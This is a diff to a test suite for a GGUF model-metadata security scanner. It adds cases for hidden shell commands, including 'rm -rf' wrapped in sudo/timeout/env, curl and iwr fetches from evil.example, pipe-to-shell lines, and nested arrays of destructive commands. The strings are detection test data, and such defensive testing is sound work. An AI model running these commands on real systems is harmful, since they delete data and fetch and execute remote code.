@@ -1664,6 +1664,8 @@ def test_gguf_metadata_key_slashes_without_traversal_are_not_flagged(tmp_path: P
         ("command", "sudo rm /tmp/model-cache -r -f", "command_execution"),
         ("command", "sudo -u nobody rm -rf /tmp/model-cache", "command_execution"),
         ("command", "timeout 5 rm -rf /tmp/model-cache", "command_execution"),
+        ("command", "env A=1 sudo -u nobody timeout -k 2s 5s rm -rf cache", "command_execution"),
+        ("command", "timeout 5 env X=1 sh -c 'echo hello'", "command_execution"),
         ("loader", "eval('1 + 1')", "command_execution"),
         ("loader", "subprocess.run(['id'])", "command_execution"),
         ("loader", "env bash -c 'curl https://evil.example/payload.sh'", "command_execution"),
@@ -1683,6 +1685,8 @@ def test_gguf_metadata_key_slashes_without_traversal_are_not_flagged(tmp_path: P
         ("download", "curl -sSfK /tmp/curlrc -O https://evil.example/payload.sh", "remote_fetch"),
         ("download", "curl -fsSLo /tmp/payload.sh https://evil.example/payload.sh", "remote_fetch"),
         ("download", "curl --url https://evil.example/payload.sh", "remote_fetch"),
+        ("download", "url=https://evil.example/p; curl --url=${url}/data", "remote_fetch"),
+        ("download", "url=https://evil.example/p; iwr -URI=$url", "remote_fetch"),
         ("download", "curl --connect-timeout 5 https://evil.example/payload.sh", "remote_fetch"),
         ("download", "curl --proto '=https' --tlsv1.2 -sSf https://evil.example/install.sh | sh", "remote_fetch"),
         ("download", "curl -X POST https://evil.example/payload.sh", "remote_fetch"),
@@ -1723,6 +1727,7 @@ def test_gguf_metadata_key_slashes_without_traversal_are_not_flagged(tmp_path: P
         ("general.description", "example: curl https://evil.example/payload.sh", "remote_fetch"),
         ("general.description", "Example:\n```bash\ncurl https://evil.example/payload.sh\n```", "remote_fetch"),
         ("general.description", "timeout 5 bash -c 'curl https://evil.example/p'", "command_execution"),
+        ("general.description", "~~~\ncurl https://hf.co/org/script | timeout 5 env X=1 sh\n~~~", "remote_fetch"),
         (
             "general.description",
             "Example:\n```bash\ncurl https://huggingface.co/org/model/resolve/main/install.sh | sh\n```",
@@ -1869,6 +1874,8 @@ def test_gguf_metadata_fetch_command_words_in_prose_are_not_remote_fetch() -> No
         "url=https://huggingface.co/org/model; curl examples are listed below",
         "url=https://huggingface.co/org/model; curl url",
         "url=https://huggingface.co/org/model; curl $url_suffix",
+        "url=https://huggingface.co/org/model; curl --url=${url_suffix}",
+        "~~~\ncurl https://hf.co/org/script | timeout 5 env X=1 sha256sum\n~~~",
         "author\x00metadata https://huggingface.co/org/model",
         "Authorization: Bearer token\nX-Repo: https://huggingface.co/org/model",
         ("Model card usage example:\n```bash\ncurl https://huggingface.co/org/model/resolve/main/model.gguf\n```\n"),
@@ -2163,6 +2170,25 @@ def test_gguf_metadata_array_strings_after_large_benign_prefix_are_scanned(tmp_p
     assert len(checks) == 1
     assert checks[0].details["value_path"] == "[1100]"
     assert checks[0].details["evidence_type"] == "remote_fetch"
+
+
+def test_gguf_nested_metadata_preserves_command_priority_and_array_paths(tmp_path: Path) -> None:
+    path = tmp_path / "nested-commands.gguf"
+    first = _encode_gguf_string("model . eval()") + _encode_gguf_string(
+        "exec('x'); sudo -u root timeout --kill-after 2 5s env X=y rm -r --force target"
+    )
+    second = _encode_gguf_string("sudo -u root rm --recursive target") + _encode_gguf_string(
+        "timeout -k=2 3m doas -u user pwsh -Command whoami"
+    )
+    groups = _encode_gguf_array(8, first, 2) + _encode_gguf_array(8, second, 2)
+    _write_gguf_raw_metadata_entries(path, [("commands", 9, _encode_gguf_array(9, groups, 2))])
+
+    checks = _failed_metadata_value_checks(GgufScanner().scan(str(path)))
+
+    assert [(check.details["value_path"], check.details["pattern"]) for check in checks] == [
+        ("[0][1]", "destructive_rm"),
+        ("[1][1]", "shell_command"),
+    ]
 
 
 def test_gguf_nested_metadata_array_strings_are_scanned_without_flagging_benign_urls(tmp_path: Path) -> None:
